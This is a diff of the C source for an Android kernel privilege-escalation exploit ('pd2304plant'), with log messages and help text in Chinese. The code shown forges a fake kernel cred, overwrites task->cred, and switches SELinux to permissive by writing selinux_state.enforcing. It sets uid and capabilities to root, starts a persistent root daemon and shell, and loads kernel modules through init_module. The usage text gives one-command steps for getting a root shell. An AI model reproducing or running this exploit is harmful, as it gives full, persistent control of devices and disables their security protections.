+			hold_forever("这一发没命中");
 		}
 		logf("  [OK]\n");
 	}
@@ -6844,7 +6844,7 @@ static int root_mode(unsigned char *raw)
 			logf("[root] 全部直写后 内核态 Uid: %d %d %d %d  State=%c\n",
 			     u[0], u[1], u[2], u[3], pst);
 		else
-			logf("[root] [!] 读不到 /proc/%d/status（holder 不见了）\n",
+			logf("[root] [!] 读不到 /proc/%d/status\n",
 			     (int) H);
 
 		if ((g_creds_mask & CR_UID) && u[0] != 0) {
@@ -6857,12 +6857,12 @@ static int root_mode(unsigned char *raw)
 			goto out;
 		}
 		if (g_creds_mask & CR_UID)
-			logf("[+] cred->uid/gid = 0 已落地（内核 /proc 回读，不是猜的）\n");
+			logf("[+] cred->uid/gid = 0 已落地\n");
 		else if (g_creds_mask & CR_FAKE)
 			logf("[+] task->cred 已换成页内假 cred（Uid 0 0 0 0 + CapEff 满，"
 			     "内核 /proc 回读）\n");
 		else
-			logf("[+] 本次没选 uid（--creds 里没写 uid），跳过 uid==0 判据\n");
+			logf("[+] 本次没选 uid，跳过 uid==0 判据\n");
 	}
 	/*
 	 * ===== 唤醒 holder：只让它报告，【不发任何 setuid 系 syscall】 =====
@@ -6894,7 +6894,7 @@ static int root_mode(unsigned char *raw)
 
 		if (read_st_stage(st_fd, &r2, 4000, 2) == 0) {
 			if (r2.setuid_ret == -2)
-				logf("[root] holder#2：未提权（直写路径，不发 setuid）"
+				logf("[root] holder#2：未提权"
 				     " uid=%d euid=%d\n", r2.uid, r2.euid);
 			else
 				logf("[root] holder#2：setresgid=%d/%d setresuid=%d/%d "
@@ -6967,22 +6967,22 @@ static int root_mode(unsigned char *raw)
 			     "没收到最终报告");
 			logf("[-] 这很重要：本次全程【未发任何 setuid 系 syscall】，\n");
 			logf("[-] 所以不是 vr.ko 对提权的反应，是另一回事。看三处：\n");
-			logf("[-]   1) holder#2 有没有回报（没有 = 死在那行之前）\n");
+			logf("[-]   1) holder#2 有没有回报\n");
 			logf("[-]   2) 写 euid/fsuid 的那几发是不是把 cred 写坏了\n");
 			logf("[-]   3) dmesg / tombstone 里有没有 selinux denial\n");
 			rc = 3;
 			goto out;
 		}
-		logf("\n[+] 四元组对照：Uid: %d %d %d %d（uid euid suid fsuid）\n",
+		logf("\n[+] 四元组对照：Uid: %d %d %d %d\n",
 		     u[0], u[1], u[2], u[3]);
 		if (u[0] == 0 && u[1] == 0 && u[2] == 0 && u[3] == 0)
 			logf("[+] PROVEN #2: uid=euid=suid=fsuid 全 0"
-			     "（每一发都是直写 + /proc 回读）\n");
+			     "\n");
 		else
-			logf("[i] 不是全 0 是正常的：suid / sgid（Uid 第 3 段）默认不打。\n"
+			logf("[i] 不是全 0 是正常的：suid / sgid默认不打。\n"
 			     "[i] 它只在 setuid() 恢复时用，而本程序全程不发 setuid 系 syscall。\n"
-			     "[i] 要四段全 0 就加 --full（多一发 cred+0x0c）。\n"
-			     "[i] 关键不是四段全 0，而是：uid==0 且 cred->user->uid==0（否则 exec 被杀）。\n");
+			     "[i] 要四段全 0 就加 --full。\n"
+			     "[i] 关键不是四段全 0，而是：uid==0 且 cred->user->uid==0。\n");
 		logf("[+] PROVEN #3: 全程未发 setuid 系 syscall，且过了 5 秒仍存活\n");
 	}
 
@@ -7034,7 +7034,7 @@ static int root_mode(unsigned char *raw)
 				if (g_creds_mask & CR_USER) {
 					pin2 = spawn_pinner(H);
 					if (pin2 > 0)
-						logf("[root] 钉页进程 pid=%d（comm=pd2304pin，握着喷洒 fd）：\n"
+						logf("[root] 钉页进程 pid=%d：\n"
 						     "[root]   即使本进程被 kill，那一页也不会回收，shell 继续可用。\n",
 						     (int) pin2);
 				} else if (g_creds_mask & CR_UROOT) {
@@ -7053,11 +7053,11 @@ static int root_mode(unsigned char *raw)
 						     WTERMSIG(wst));
 						if (WTERMSIG(wst) == 9) {
 							logf("[!] SIGKILL(9) = vr.ko 的凭证转换钩子"
-							     "（execve -> install_exec_creds -> commit_creds）。\n");
+							     "。\n");
 							if ((g_creds_mask & CR_USER))
-								logf("[!] 本次打了 user（mode 3），所以判据①不成问题。\n"
-								     "[!] 那就看 ③ caps（任一项 >> 41）、\n"
-								     "[!] ④ thread_keyring（cred+0x68 非 0）、\n"
+								logf("[!] 本次打了 user，所以判据①不成问题。\n"
+								     "[!] 那就看 ③ caps、\n"
+								     "[!] ④ thread_keyring、\n"
 								     "[!] ⑤ task+0x3e bit5。\n"
 								     "[!] 最可能：mode 3 那一发没中（它不可回读，\n"
 								     "[!] 程序无法自检）-> 重跑一次，或先跑 selinux。\n");
@@ -7087,7 +7087,7 @@ static int root_mode(unsigned char *raw)
 				if (g_creds_mask & CR_USER) {
 					pin = spawn_pinner(H);
 					logf("\n[root] 钉页进程 pid=%d"
-					     "（comm=pd2304pin，握着喷洒 fd）\n",
+					     "\n",
 					     (int) pin);
 				} else if (g_creds_mask & CR_UROOT) {
 					logf("\n[root] cred->user = 静态 root_user，不需要钉页进程\n");
@@ -7128,7 +7128,7 @@ static int root_mode(unsigned char *raw)
 				}
 				goto out;
 			}
-			logf("[root] holder 4s 内没退出（已活过 5s，可能只是还在跑）\n");
+			logf("[root] holder 4s 内没退出\n");
 			rc = 0;
 			goto out;
 		}
@@ -7310,9 +7310,9 @@ static int fake_mode(unsigned char *raw)
 	 * 所以这不是概率问题，是必然。直接拒绝运行。
 	 */
 	if (g_arm_all) {
-		logf("[!] --arm all 已被禁用：必死（见 docs §5.12）。\n");
+		logf("[!] --arm all 已被禁用：必死。\n");
 		logf("[!]   it_lock@0x20 被 24 网格覆写 -> spinlock 永不释放\n");
-		logf("[!] 改用单 arm（默认），并看 [m2] node 落点 / delta 行\n");
+		logf("[!] 改用单 arm，并看 [m2] node 落点 / delta 行\n");
 		return 1;
 	}
 
@@ -7385,7 +7385,7 @@ retry_leak:
 		int ev = selinux_enforce();
 		int ok = 0;
 
-		logf("[*] SELinux enforce=%d（0=permissive 1=enforcing -1=读不到）\n",
+		logf("[*] SELinux enforce=%d\n",
 		     ev);
 		logf("[*] fake cred 装上后子进程 SID=kernel，enforcing 下必 EACCES。\n");
 		logf("[*] 先跑参考实现的 stage 1：selinux_state.enforcing = 0\n");
@@ -7396,18 +7396,18 @@ retry_leak:
 			     ALIAS_SELINUX_STATE - 7);
 			if (stage_write(ALIAS_SELINUX_STATE - 7, 0, "selinux", raw,
 					1, NULL) != 0) {
-				logf("[-] selinux plant miss（burst 没抢到页）\n");
+				logf("[-] selinux plant miss\n");
 				drain_pool();
 				continue;
 			}
 			ev2 = selinux_enforce();
 			logf("  enforce=%d\n", ev2);
 			if (ev2 == 0) {
-				logf("[+] PROVEN: selinux permissive（可回读，是真证据）\n");
+				logf("[+] PROVEN: selinux permissive\n");
 				ok = 1;
 			} else if (ev2 < 0) {
 				/* 参考实现同样处理：读不到就信任这次写 */
-				logf("[!] enforce 读不到，按参考实现信任这次写（不可验证）\n");
+				logf("[!] enforce 读不到，按参考实现信任这次写\n");
 				ok = 1;
 			} else {
 				logf("[-] 还是 enforcing，重打\n");
@@ -7425,9 +7425,9 @@ retry_leak:
 			return 1;
 		}
 		drain_pool();
-		logf("[+] stage 1 完成，进入 stage 3（fake cred）\n");
+		logf("[+] stage 1 完成，进入 stage 3\n");
 	} else {
-		logf("[*] SELinux 已是 permissive（enforce=0），跳过 stage 1\n");
+		logf("[*] SELinux 已是 permissive，跳过 stage 1\n");
 	}
 
 	/*
@@ -7462,7 +7462,7 @@ retry_leak:
 			     off, t2);
 			g_hold_pages = 1;
 			if (stage_write(t2, 2, "m2cred", raw, 3, &p2) != 0) {
-				logf("[m2] 写原语本身没中（burst hit=0）\n");
+				logf("[m2] 写原语本身没中\n");
 				return 1;
 			}
 			m2_readback(t2, p2.A,
@@ -7480,7 +7480,7 @@ retry_leak:
 
 	/* stage：装 fake cred。落点是 task->cred，写入值是 node（我们页内） */
 	memset(&fc, 0, sizeof(fc));
-	logf("[+] fake cred target=%#llx mode=2（整个假 cred 盖在受害 node 上）\n",
+	logf("[+] fake cred target=%#llx mode=2\n",
 	     task + OFF_TASK_CRED);
 	/*
 	 * 【必须钉住喷洒页】
@@ -7557,13 +7557,13 @@ retry_leak:
 		     md == 5 ? "m5：pc=page+PRED，假 cred/head/pid 都在页内" :
 		     md == 4 ? "gridptr：pc=page+0x1f08" :
 		     md == 2 ? "slot：pc=node 自指" :
-			       "zero：pc=0（实测可用，只能写 0）");
+			       "zero：pc=0");
 		if (md == 0)
 			logf("[!] 未指定 PD2304_M2/M4/M5，本发不会写 task->cred\n");
 		if (md && stage_write(task + OFF_TASK_CRED, md, "fakecred", raw, 3,
 				&fc) != 0) {
 		logf("[-] fake cred write missed\n");
-		logf("[-] miss 时树是干净的（pc!=0 -> root 未被污染），重启后可重跑\n");
+		logf("[-] miss 时树是干净的，重启后可重跑\n");
 		if (go_fd >= 0)
 			close(go_fd);
 		if (st_fd >= 0)
@@ -7671,12 +7671,12 @@ retry_leak:
 			 * 子进程第一次 current_cred() / current_sid() 就 oops 了，
 			 * 根本跑不到 write() 那条语句。
 			 */
-			logf("[+] 命中（报告被拒，但 exit=200 就是证据）\n");
+			logf("[+] 命中\n");
 			logf("[+]   child 自己的 getuid() != %d => task->cred 已指向"
 			     "我们页内的假 cred\n", base_uid);
 			logf("[+]   报告写不出去 = SID=kernel 在 enforcing 下没有"
 			     " file_permission 的 allow\n");
-			logf("[+]   （参考实现把同一现象记成 exit=132；本次是 200）\n");
+			logf("[+]   \n");
 			got = 1;        /* 后续不再重复发 'R' 握手 */
 		} else {
 			/*
@@ -7688,18 +7688,18 @@ retry_leak:
 			const char *why;
 
 			if (code == 200)
-				why = "⚠ 这是命中：cred 已换上（getuid 变了），只是报告被拒；"
+				why = "⚠ 这是命中：cred 已换上，只是报告被拒；"
 				      "不应走到这里，请报告这行日志";
 			else if (code == 201)
-				why = "cred 根本没变（没写到 task->cred）";
+				why = "cred 根本没变";
 			else if (code == -13)
-				why = "被 SIGPIPE 杀（报告管道读端被关，与 cred 无关）";
+				why = "被 SIGPIPE 杀";
 			else if (code > 0)
-				why = "子进程自己退出了（非 200/201）";
+				why = "子进程自己退出了";
 			else if (code < 0)
 				why = "被信号杀死";
 			else if (alive)
-				why = "子进程还活着，但没回报告（卡在 read？）";
+				why = "子进程还活着，但没回报告";
 			else
 				why = "子进程已回收，exit 读不到";
 			logf("[-] 第 %d 发没命中：%s（exit=%d State=%c）\n", attempt,
@@ -7723,10 +7723,10 @@ retry_leak:
 				goto retry_leak;
 			}
 			logf("[-] %d 发全部没中。按 [chk] 里的 exit 定性：\n", g_fake_tries);
-			logf("[-]   exit=200 -> 命中（cred 已换，只是报告被 SELinux 拒）——"
+			logf("[-]   exit=200 -> 命中——"
 			     "不会走到这里\n");
-			logf("[-]   exit=201 -> cred 根本没变（task 地址 / OFF_TASK_CRED 不对）\n");
-			logf("[-]   exit=-13 -> 被 SIGPIPE 杀（报告管道读端被关，与 cred 无关）\n");
+			logf("[-]   exit=201 -> cred 根本没变\n");
+			logf("[-]   exit=-13 -> 被 SIGPIPE 杀\n");
 			return 1;
 		}
 	}
@@ -7751,7 +7751,7 @@ retry_leak:
 	if (write(go_fd, "G", 1) != 1) {
 		logf("[!] wake write failed: %s (go_fd=%d)\n", strerror(errno),
 		     go_fd);
-		logf("[!] EPIPE = 子进程已先退出（读端关闭），它没走到 setresuid，"
+		logf("[!] EPIPE = 子进程已先退出，它没走到 setresuid，"
 		     "不是被判\n");
 	}
 	/*
@@ -7784,18 +7784,18 @@ retry_leak:
 	 * setgid_ret/setuid_ret 全是 memset 的 0。把 0/0 当成
 	 * “setresuid 返回 0 但 id 没变”会得出完全错误的结论。
 	 */
-	logf("\n[+] 唤醒 holder（'G'）：它自己不做 cred 转换，只 fork worker\n");
-	logf("    （holder 的 cred!=real_cred，调 setresuid 必撞 commit_creds 的 BUG_ON）\n");
+	logf("\n[+] 唤醒 holder：它自己不做 cred 转换，只 fork worker\n");
+	logf("    \n");
 	{
 		struct child_report rep;
 		struct pollfd pf = {.fd = st_fd, .events = POLLIN};
 
 		if (poll(&pf, 1, 10000) > 0 &&
 		    read(st_fd, &rep, sizeof(rep)) == (ssize_t) sizeof(rep)) {
-			logf("[+] holder#2（唤醒回执）：uid=%d euid=%d\n",
+			logf("[+] holder#2：uid=%d euid=%d\n",
 			     rep.uid, rep.euid);
 			logf("    ↑ 这两个数就是假 cred 的 uid/euid"
-			     "（= node 和 target 的高 32 位），非 0 是正常现象，\n");
+			     "，非 0 是正常现象，\n");
 			logf("    不是“提权失败”。holder 的任务只是 fork worker 并把页钉住。\n");
 		} else {
 			logf("[-] 没收到 holder#2 -> 它在 commit_creds 那一刻消失了\n");
@@ -7820,7 +7820,7 @@ retry_leak:
 		} while (w < 0 && errno == EINTR);
 		if (w > 0) {
 			if (WIFSIGNALED(st))
-				logf("[!] holder 被信号 %d 杀掉（vr 判据没过）\n",
+				logf("[!] holder 被信号 %d 杀掉\n",
 				     WTERMSIG(st));
 			else
 				logf("[+] holder 退出 exit=%#x\n", st);
@@ -7863,19 +7863,19 @@ retry_leak:
 		 * 调用方（root_flow）接着去连 daemon 拿 shell。
 		 */
 		logf("\n[+] rootd 已常驻：worker 转守护，页由它握着\n");
-		logf("[+] 本进程可以正常退出（不 park）；收尾：pd2304plant clean\n");
+		logf("[+] 本进程可以正常退出；收尾：pd2304plant clean\n");
 		return 0;
 	}
 	if (g_pin > 0) {
 		logf("\n[+] 载体页由 pin 进程 pid=%d 握着，本进程可以正常退出。\n",
 		     (int) g_pin);
-		logf("[+] 收尾：pd2304plant clean --kill-pin（同 uid 即可，不需要 root）\n");
+		logf("[+] 收尾：pd2304plant clean --kill-pin\n");
 		logf("[+]   它一死，页才回 buddy；那一步是否安全同样未验证。\n");
 		return 0;
 	}
-	logf("\n[+] 载体页还钉在本进程的 socket 里（fake cred 指向它的中间），\n");
+	logf("\n[+] 载体页还钉在本进程的 socket 里，\n");
 	logf("[+] 本进程不能退出，从此常驻；SIGKILL 之外杀不掉。\n");
-	logf("[+] 想让它可清：PD2304_PIN=1 重跑（见 pin_start 那段注释）。\n");
+	logf("[+] 想让它可清：PD2304_PIN=1 重跑。\n");
 	park_forever("fake cred page held; reboot to clean");
 	return 0;	/* 不可达，仅为消掉 missing return 告警 */
 }
@@ -8359,7 +8359,7 @@ static int rootd_stop(void)
 	close(fd);
 	usleep(300000);
 	if (rootd_probe())
-		logf("[rootd-stop] [!] 还活着（可能有别的 daemon 在跑）\n");
+		logf("[rootd-stop] [!] 还活着\n");
 	else
 		logf("[rootd-stop] 已确认退出\n");
 	return 0;
@@ -8409,9 +8409,9 @@ static int root_flow(unsigned char *raw)
 	g_fake_md = 2;		/* 整块假 cred 盖在受害 node 上（已实测） */
 
 	logf("=== root：假 cred -> 真 cred -> rootd -> shell ===\n");
-	logf("[*] ① fake cred 盖上 holder 的 task->cred（mode 2）\n");
+	logf("[*] ① fake cred 盖上 holder 的 task->cred\n");
 	logf("[*] ② holder fork worker，setresuid(0,0,0) 让内核 memcpy 出真 cred\n");
-	logf("[*] ③ worker 不 exec，直接变 rootd（sid=kernel + FULLCAP）\n");
+	logf("[*] ③ worker 不 exec，直接变 rootd\n");
 	logf("[*] ④ holder 交页自退；本进程不 park，改当 su 客户端\n\n");
 
 	rc = fake_mode(raw);
@@ -8432,14 +8432,14 @@ static int root_flow(unsigned char *raw)
 		if (!ok) {
 			logf("[-] rootd 没在监听（abstract:%s）\n", ROOTD_NAME);
 			logf("[-] 查一下：ps -A -o PID,PPID,NAME | grep '[p]d2304'\n");
-			logf("[-] 常见原因：daemon bind 失败（旧 daemon 占着名字）\n");
+			logf("[-] 常见原因：daemon bind 失败\n");
 			return 1;
 		}
 	}
 
 	logf("\n[+] rootd 已就绪：uid=0 + FULLCAP，SELinux=permissive\n");
 	logf("[+] 下面就是 root shell。退出后本进程正常结束，rootd 继续常驻。\n");
-	logf("[+] 清理：pd2304plant clean（先停 rootd，再清 tracefs/文件/SELinux）\n\n");
+	logf("[+] 清理：pd2304plant clean\n\n");
 
 	return rootd_client(0, NULL);
 }
@@ -8576,10 +8576,10 @@ static int credonly_mode(unsigned char *raw)
 		logf("[!]   pc 就得等于假 cred 的地址，而那一定 != node -> rb_leftmost 被写成\n");
 		logf("[!]   垃圾指针 -> 100%% 死在 reap。假 cred 放 node 上也不行：\n");
 		logf("[!]   cred->uid 读到的是指针高 32 位 = 0xffffff80。\n");
-		logf("[!]   真要复现取证： PD2304_CREDPTR=1 credonly（会重启）\n");
+		logf("[!]   真要复现取证： PD2304_CREDPTR=1 credonly\n");
 		return 2;
 	}
-	logf("=== credonly: 单发整块 cred 替换（不跑前面三发改 uid）===\n");
+	logf("=== credonly: 单发整块 cred 替换===\n");
 	logf("[!] 已知：本机 5/5 死在 reap 的 rb_erase。下面是取证，不是能用版。\n");
 	logf("[!] 跑前先确认： adb shell ls /sys/fs/pstore/\n");
 	logf("[!] 死了之后： cat /sys/fs/pstore/console-ramoops-0 | tail -150\n");
@@ -8617,7 +8617,7 @@ static int credonly_mode(unsigned char *raw)
 			pause();
 	}
 
-	logf("[+] rb_erase + waitpid 都活着回来了（这一发在之前 5 次里都是死点）\n");
+	logf("[+] rb_erase + waitpid 都活着回来了\n");
 
 	/* 让 holder 自己报一次 uid（它读的是 current->cred，也就是被我们换的那个） */
 	if (go_fd >= 0) {
@@ -8630,10 +8630,10 @@ static int credonly_mode(unsigned char *raw)
 		struct child_report rep;
 
 		if (read_st_stage(st_fd, &rep, 5000, 1) == 0)
-			logf("[c] holder 自报（current->cred）: uid=%d euid=%d\n",
+			logf("[c] holder 自报: uid=%d euid=%d\n",
 			     rep.uid, rep.euid);
 		else
-			logf("[-] 没收到 holder#1 报告（它可能在写的那一刻就没了）\n");
+			logf("[-] 没收到 holder#1 报告\n");
 		close(st_fd);
 		st_fd = -1;
 	}
@@ -8652,7 +8652,7 @@ static int credonly_mode(unsigned char *raw)
 		if (read_proc_state(H, u, &pst) == 0) {
 			if (read_proc_caps(H, &eff, &prm, &bnd) != 0)
 				eff = prm = bnd = 0;
-			logf("[c] /proc/%d/status（real_cred）: Uid %d %d %d %d  "
+			logf("[c] /proc/%d/status: Uid %d %d %d %d  "
 			     "State=%c  CapBnd=%#llx\n", (int) H, u[0], u[1], u[2],
 			     u[3], pst, bnd);
 			logf("[c]   这里显示 2000 是【正常】的：它读的是 real_cred。\n");
@@ -8664,7 +8664,7 @@ static int credonly_mode(unsigned char *raw)
 	logf("\n[c] 判据：holder 自报 uid=0 => *(task+0x798) 真的被换成了页内假 cred。\n");
 	logf("[c] 但这不代表能用：real_cred 还是旧的，\n");
 	logf("[c]   它一旦 execve 就会在 commit_creds 的 BUG_ON(task->cred != old) 上 BUG。\n");
-	logf("\n[!] 本进程必须继续活着（假 cred 在我们喷洒的页里）。\n");
+	logf("\n[!] 本进程必须继续活着。\n");
 	logf("[!] 结束只能 adb reboot；不要 kill 本进程，也不要让 holder 退出。\n");
 	for (;;)
 		pause();
@@ -8985,7 +8985,7 @@ int main(int argc, char **argv)
 
 			g_creds_given = 1;
 			if (bad)
-				logf("[!] --creds 里有 %d 个无法识别的名字（已忽略）\n",
+				logf("[!] --creds 里有 %d 个无法识别的名字\n",
 				     bad);
 		} else if (!strcmp(argv[i], "--what") && argv[i + 1]) {
 			g_one_what = argv[++i];
@@ -9084,7 +9084,7 @@ int main(int argc, char **argv)
 				     "且不落 oops。\n[!]   若日志停在 [reap] 而没有后续，"
 				     "优先怀疑 WARN，而不是我们的写。\n", pv);
 			else
-				logf("[i] panic_on_warn=0（WARN 不会重启，卡死就是真卡死）\n");
+				logf("[i] panic_on_warn=0\n");
 		} else {
 			logf("[?] 读不到 /proc/sys/kernel/panic_on_warn\n");
 		}
@@ -9202,7 +9202,7 @@ int main(int argc, char **argv)
 			 * 自指节点的 RB_EMPTY_NODE() 为真，timerqueue_del 开头的
 			 * WARN_ON_ONCE 一定会响；panic_on_warn=1 时那就是直接重启。
 			 */
-			logf("[-] panic_on_warn=1，拒绝运行（自指节点必吃 WARN）\n");
+			logf("[-] panic_on_warn=1，拒绝运行\n");
 			return 1;
 		}
 		gethostname(b0, sizeof b0 - 1);
@@ -9221,7 +9221,7 @@ int main(int argc, char **argv)
 			drain_pool();
 		}
 		logf("[-] nodename 未变 -> rb_erase 没在我们的 payload 上跑过\n");
-		logf("[-] （这是行为判据，不是回读；所以与“我们持有哪片页”无关）\n");
+		logf("[-] \n");
 		return 1;
 	}
 	if (argc > 1 && !strcmp(argv[1], "vr"))
@@ -9328,7 +9328,7 @@ int main(int argc, char **argv)
 		 */
 		if (m & (CR_USER | CR_UROOT))
 			g_hold_pages = 1;
-		logf("[one] 单发隔离测试：--creds %s（其余字段一律不动）\n",
+		logf("[one] 单发隔离测试：--creds %s\n",
 		     g_one_what);
 		logf("[one] post=%s；跑完看的是 plant1 reaped 活不活\n",
 		     post_name());
@@ -9341,12 +9341,12 @@ int main(int argc, char **argv)
 		 */
 		if (creds_prune_done()) {
 			if (g_post == P_SHELL || g_post == P_SETID) {
-				logf("[+] 已经是 root（无需植入），直接进 shell\n");
+				logf("[+] 已经是 root，直接进 shell\n");
 				exec_root_shell();
 				return 1;
 			}
 			if (g_post == P_ROOTD) {
-				logf("[+] 已经是 root（无需植入），直接转常驻守护\n");
+				logf("[+] 已经是 root，直接转常驻守护\n");
 				rootd_run();
 				return 1;
 			}
@@ -9365,32 +9365,32 @@ int main(int argc, char **argv)
 	     "pd2304plant");
 	logf("  root   【推荐·对标 miro】一行拿到 permissive + FULLCAP 的 root shell\n"
 	     "         假 cred -> rootd -> shell；退出 shell 后 rootd 继续常驻\n"
-	     "         收尾：pd2304plant clean（停 rootd + 清 tracefs/文件/SELinux）\n"
+	     "         收尾：pd2304plant clean\n"
 	     "         注：`root <选项>` 仍走旧的 4~5 发逐字段写路线\n");
-	logf("  shell  【一条命令直接给 root shell（uid=0，无 cap）】\n"
+	logf("  shell  【一条命令直接给 root shell】\n"
 	     "         = root --creds uid,euid,fsuid,bset,user --post shell\n"
-	     "         user 那一发（mode 3）是必需的：不给 cred->user 换成\n"
+	     "         user 那一发是必需的：不给 cred->user 换成\n"
 	     "         页内假 user_struct，execve 就会吃 vr 判据② 的 SIGKILL(9)\n");
-	logf("  caps   目前与 shell 完全相同（本机 CapBnd=0x8000c0，写不写 bset 都拿不到新 cap）\n");
-	logf("  rootd  同 shell 的 cred 但转常驻守护（要反复连才用，多一步 su）\n");
+	logf("  caps   目前与 shell 完全相同\n");
+	logf("  rootd  同 shell 的 cred 但转常驻守护\n");
 	logf("  su [-c \"cmd\"]   连常驻 daemon；rootd-stop 让它退出\n");
-	logf("  sites  量出 timer/cred/task 三个常量（零风险，先跑这个）\n");
-	logf("  credleak  只验证 cred 地址能拿到（零内核写）\n");
+	logf("  sites  量出 timer/cred/task 三个常量\n");
+	logf("  credleak  只验证 cred 地址能拿到\n");
 	logf("  one --what X   【单发隔离测试】只打 1 发，不跑前面三发改 uid\n"
 	     "         X = uid|euid|fsuid|suid|bset|user|uroot|capeff\n"
-	     "         one --what uid    1 发零写（pc=0）\n"
-	     "         one --what user   1 发 mode 3（pc=页内 node）\n"
-	     "         one --what capeff 1 发 mode 3，写 cred+0x34（拿 CAP_SYS_MODULE）\n"
+	     "         one --what uid    1 发零写\n"
+	     "         one --what user   1 发 mode 3\n"
+	     "         one --what capeff 1 发 mode 3，写 cred+0x34\n"
 	     "         one --what uroot  【已知必死】pc=root_user 会污染 rb_leftmost，\n"
 	     "                           需 PD2304_UROOT=1 才能跑，仅作对照\n"
 	     "         默认 post=exit；跑完只看 plant1 reaped 活不活\n");
 	logf("  setid  【两发】uid+user 后由 holder 调 setresuid(0,0,0) 补齐\n"
 	     "         = root --creds uid,user --post setid\n"
-	     "         得到完整 0 0 0 0，成功率约 0.6^2（4 发的 0.6^4 的三倍）\n");
-	logf("  dacroot【两发】只写 euid+fsuid，不碰 user（不吃 vr，不依赖喷洒页）\n"
+	     "         得到完整 0 0 0 0，成功率约 0.6^2\n");
+	logf("  dacroot【两发】只写 euid+fsuid，不碰 user\n"
 	     "         = root --creds euid,fsuid --post shell，id 显示 uid=2000\n");
 	logf("  capready 【一发】往真 cred 的 cap_effective 里塞 0xffffffXX\n"
-	     "         = root --creds capeff --post exit（不 exec、不碰 uid）\n"
+	     "         = root --creds capeff --post exit\n"
 	     "         得到 CAP_SYS_MODULE(16) / CAP_SYS_ADMIN(21) \n"
 	     "         + 其余位 8..31；CapEff 可回读，这是拿 caps 的正路\n");
 	logf("  ksud    【一键·一发·推荐】capeff 后直接跑 ksud late-load\n"
@@ -9398,51 +9398,51 @@ int main(int argc, char **argv)
 	     "         用法： adb push ksud /data/local/tmp/ ; chmod 755\n"
 	     "                pd2304plant ksud\n");
 	logf("  insmod [ko]  【一发】自己 init_module，成功后跑 ksud late-load\n"
-	     "         默认 /data/local/tmp/kernelsu.ko（需自己放好且版本匹配）\n"
+	     "         默认 /data/local/tmp/kernelsu.ko\n"
 	     "         --then <cmd> 换命令；--then \"\" 不跑\n");
 	logf("  pwn [ko]     【一键·四发】uid 0 + caps 再 init_module\n"
-	     "         只当 .ko 在 shell 读不到的路径时才需要（成功率高 0.6^3 倍）\n");
+	     "         只当 .ko 在 shell 读不到的路径时才需要\n");
 	logf("  fakeshell 【一条命令】整块假 cred → uid=0 + FULLCAP 的 root shell\n"
 	     "         参考项目同款：假 cred 铺在受害 node 上，task->cred = node\n"
-	     "         （pc=node自指 ⇒ RB_EMPTY_NODE ⇒ 不污染 rb_leftmost）\n"
-	     "         【必需】先跑 selinux stage 1（本命令内部已自动做并回读验证）：\n"
+	     "         \n"
+	     "         【必需】先跑 selinux stage 1：\n"
 	     "         cred 一换，子进程 SID=kernel，enforcing 下写管道/exec 全 EACCES，\n"
-	     "         参考实现的握手在该状态必失联（exit=132）。\n"
+	     "         参考实现的握手在该状态必失联。\n"
 	     "         【成功后的 post】直接 execve(/system/bin/sh -i)：\n"
-	     "         提示符就是 root（不是跑 ksu_stage.sh）；敲 exit 才回退。\n"
-	     "         要跑 ksud 请用：pd2304plant ksud / insmod [ko]（那些是 P_THEN）\n"
+	     "         提示符就是 root；敲 exit 才回退。\n"
+	     "         要跑 ksud 请用：pd2304plant ksud / insmod [ko]\n"
 	     "         失效时看 [chk] 那行的 exit：200=命中，201=根本没写到\n");
 	logf("  clean   【收尾】把内核全局状态改回去：删 tracefs trigger、还原\n"
-	     "         buffer_size_kb、删临时脚本、SELinux 回 enforcing（回读验证）\n"
-	     "         必须在 root shell exit（看到 \"[+] holder 退出\"）之后再跑\n"
+	     "         buffer_size_kb、删临时脚本、SELinux 回 enforcing\n"
+	     "         必须在 root shell exit之后再跑\n"
 	     "         clean keep-selinux  只清前面几项，保留 permissive\n"
 	     "         ✗ 不要 kill 还活着的 pd2304plant：页回 buddy 才是真会崩的\n");
-	logf("  credonly  【已封】用 task->cred → page+0x1f00 的假 cred（mode 4）\n"
+	logf("  credonly  【已封】用 task->cred → page+0x1f00 的假 cred\n"
 	     "         pc != node ⇒ 必污染 rb_leftmost ⇒ 100%% 死在 reap\n"
-	     "         正确的整块 cred 替换就是上面的 fakeshell（mode 2）\n");
-	logf("  root 默认 4 发：uid -> euid -> fsuid -> user（会 exec 时自动带上 user）\n");
+	     "         正确的整块 cred 替换就是上面的 fakeshell\n");
+	logf("  root 默认 4 发：uid -> euid -> fsuid -> user\n");
 	logf("  root --creds A,B,C   按字段选打：uid|suid|euid|fsuid|bset|user|rootuser\n"
 	     "        uid,euid,fsuid,user      【默认/已验证】页内假 user_struct\n"
 	     "                                  shell 路径会自动 spawn pd2304pin 钉页，\n"
 	     "                                  所以父进程被 kill 也不 UAF\n"
-	     "        rootuser                 已封（实测 reap 时死机），\n"
+	     "        rootuser                 已封，\n"
 	     "                                  要试需 PD2304_UROOT=1\n"
 	     "        euid,fsuid               退路：uid 保持 2000，两发全零写\n"
 	     "        【切勿】写了 uid 却不写 user/rootuser，又不带 --post exit：\n"
-	     "        vr 判据①（user->uid == cred->uid）必败 => SIGKILL(9)\n"
-	     "        （该组合已被前置闸门拦住，不会再白撞）\n");
-	logf("  root --creds cred   整块伪造 cred（1 发，mode 4）\n"
+	     "        vr 判据①必败 => SIGKILL(9)\n"
+	     "        \n");
+	logf("  root --creds cred   整块伪造 cred\n"
 	     "        一次把 cred 里的 uid/euid/suid/fsuid 全换 0、cap_* 全 FULLCAP、\n"
-	     "        security 指向页内假 tsec（sid=kernel）\n"
-	     "        与逐字段写互斥（uid/euid/fsuid/bset/user 全被忽略）\n"
+	     "        security 指向页内假 tsec\n"
+	     "        与逐字段写互斥\n"
 	     "        判据是硬回读：/proc/<pid>/status 出现 Uid 0 0 0 0 且 CapEff 满\n");
-	logf("  root --only-uid  等价 --creds uid（1 发，只配 --post exit 用）\n");
-	logf("  root --full      默认 4 发再加 suid（5 发）\n");
-	logf("  root --with-sel  先打 selinux（+1 发）\n");
+	logf("  root --only-uid  等价 --creds uid\n");
+	logf("  root --full      默认 4 发再加 suid\n");
+	logf("  root --with-sel  先打 selinux\n");
 	logf("  root --with-vr   已作废：本机 vr 不挂 sys_exit，写 funcs 无效\n");
 	logf("  root --post X    5 秒后做什么：shell(默认)|setid|rootd|sh|exit|true|lower\n"
 	     "        shell  = execve(sh -i)，【默认】直接拿到 root shell\n"
-	     "        setid  = 先 setresuid(0,0,0) 再进 shell（只需 --creds uid 一发）\n"
+	     "        setid  = 先 setresuid(0,0,0) 再进 shell\n"
 	     "                 仅在已用 fake 换上假 cred、或 vr 已打哑时才安全\n"
 	     "        rootd  = 不 exec，转常驻守护，之后用 `su` 反复连\n");
